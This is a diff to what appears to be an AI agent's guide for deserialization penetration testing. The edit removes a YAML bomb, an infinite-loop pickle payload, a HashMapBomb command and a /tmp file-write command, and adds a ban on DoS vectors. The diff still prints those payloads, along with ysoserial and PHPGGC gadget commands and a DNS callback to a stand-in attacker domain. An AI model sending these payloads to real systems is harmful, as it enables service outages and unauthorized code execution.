@@ -90,46 +90,11 @@ print(payload)
 | **ysoserial.net** | .NET | `ysoserial.exe -f BinaryFormatter -g ObjectDataProvider -c 'command'` | .NET deserialization gadgets |
 | **PHPGGC** | PHP | `./phpggc Laravel/RCE1 system 'id'` | PHP gadget chains for popular frameworks |
 | **pickle tools** | Python | Manual crafting via `__reduce__` | Custom Python pickle payload generation |
-|| **code_execution** | All | `python3 -c "..."` | Use via code_execution tool for crafting payloads |
+| **execute_code** | All | `python3 -c "..."` | Use via `execute_code` tool for local payload inspection only |
 
-### YAML Bomb / Billion Laughs (Deserialization DoS)
+### Denial-of-Service Deserialization Vectors (Do NOT Execute)
 
-A YAML bomb exploits recursive entity expansion to exhaust server memory (also known as "Billion Laughs" attack):
-
-```yaml
-a: &a ["b","c","d","e","f","g","h","i","j","k","l","m","n","o","p"]
-b: &b [*a,*a,*a,*a,*a,*a,*a,*a,*a,*a,*a,*a,*a,*a,*a,*a]
-c: &c [*b,*b,*b,*b,*b,*b,*b,*b,*b,*b,*b,*b,*b,*b,*b,*b]
-# ... continues expanding exponentially
-```
-
-**Detection in the wild:**
-- If the app accepts YAML input (`.yml`, `.yaml`, `Content-Type: application/x-yaml`)
-- Look for endpoints that deserialize user-supplied YAML
-- B2B/API endpoints processing config files
-
-### RCE Denial of Service via Deserialization
-
-```python
-# Python pickle DoS — infinite loop (safe-ish: CPU only, no side effects)
-import pickle, base64
-
-
-class DoSPoC(object):
-    def __reduce__(self):
-        return (eval, ("[x for x in iter(int, 1)]",))  # Infinite list comprehension
-
-
-payload = base64.b64encode(pickle.dumps(DoSPoC())).decode()
-print(payload)
-# Sending this to a pickle-deserializing endpoint will hang the server
-```
-
-```java
-// Java deserialization DoS — HashMap hash-collision bomb
-// Use ysoserial's HashMapBomb gadget
-java -jar ysoserial.jar HashMapBomb 1 | base64 -w0
-```
+Do **not** send recursive YAML anchors ("Billion Laughs"), infinite-loop pickle payloads, or `HashMapBomb` gadgets to live targets. Confirm unsafe deserialization via configuration review or benign time/DNS markers only.
 
 > ⚠️ **Only use benign gadget chains (DNS lookup, sleep, timestamp). Reverse shells, file writes, and data exfiltration payloads are BLOCKED.**
 
@@ -155,11 +120,8 @@ Use benign gadget chains that demonstrate code execution without causing damage:
 ### Java (ysoserial) — DNS Lookup
 
 ```bash
-# Safe: DNS lookup to confirm code execution (no data exfiltrated)
+# Safe: DNS lookup to confirm code execution (no data exfiltrated, no file writes)
 java -jar ysoserial.jar CommonsCollections5 'nslookup attacker-controlled-domain.com' | base64 -w0
-
-# Remote target: touch a /tmp proof file (no damage, visible to tester only)
-java -jar ysoserial.jar CommonsCollections5 'touch /tmp/pentest-proof-$(whoami)'
 ```
 
 ### PHP (PHPGGC) — DNS Lookup
